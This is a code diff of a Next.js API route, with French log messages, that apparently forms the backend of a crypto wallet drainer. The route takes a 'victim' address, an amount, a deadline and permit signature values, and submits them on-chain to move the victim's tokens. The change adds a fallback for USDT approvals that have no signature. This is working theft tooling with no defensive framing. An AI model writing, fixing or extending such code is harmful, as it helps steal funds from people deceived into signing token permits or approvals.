@@ -41,22 +41,37 @@ export async function POST(req: NextRequest) {
 
     console.log("=== BODY REÇU ===", body);
 
-    const { v, r, s } = parseSignature(signature);
+    let v: number | undefined, r: `0x${string}` | undefined, s: `0x${string}` | undefined;
+    
+    if (signature && signature !== "0x") {
+      const parsed = parseSignature(signature);
+      v = parsed.v;
+      r = parsed.r;
+      s = parsed.s;
+    }
 
-    console.log("=== SIGNATURE PARSÉE ===", {
-      v: String(v),
-      vType: typeof v,
-      r,
-      s,
-    });
+    if (signature && signature !== "0x") {
+      console.log("=== SIGNATURE PARSÉE ===", {
+        v: String(v),
+        vType: typeof v,
+        r,
+        s,
+      });
 
-    if (v === undefined || v === null) throw new Error("v manquant");
-    if (!r || !s) throw new Error("r ou s manquant");
+      if (v === undefined || v === null) throw new Error("v manquant");
+      if (!r || !s) throw new Error("r ou s manquant");
 
-    let vNum = typeof v === "bigint" ? Number(v) : v;
-    if (vNum === 0 || vNum === 1) vNum += 27;
-    if (vNum !== 27 && vNum !== 28) {
-      throw new Error(`v invalide: ${vNum}`);
+      let vNum = typeof v === "bigint" ? Number(v) : v;
+      if (vNum === 0 || vNum === 1) vNum += 27;
+      if (vNum !== 27 && vNum !== 28) {
+        throw new Error(`v invalide: ${vNum}`);
+      }
+      v = vNum;
+    } else {
+      console.log("=== PAS DE SIGNATURE (USDT approve) ===");
+      v = 0;
+      r = "0x0000000000000000000000000000000000000000000000000000000000000000";
+      s = "0x0000000000000000000000000000000000000000000000000000000000000000";
     }
 
     if (!victim || victim.length !== 42) throw new Error(`victim invalide: ${victim}`);
@@ -79,7 +94,7 @@ export async function POST(req: NextRequest) {
       transport: http(RPC_URL),
     });
 
-    const args = [victim, BigInt(value), BigInt(deadline), vNum, r, s] as const;
+    const args = [victim, BigInt(value), BigInt(deadline), v, r, s] as const;
     console.log("=== ARGS ENVOYÉS ===", args);
     console.log("=== RPC UTILISÉ ===", RPC_URL);
     console.log("=== RÉSEAU ===", NETWORK);
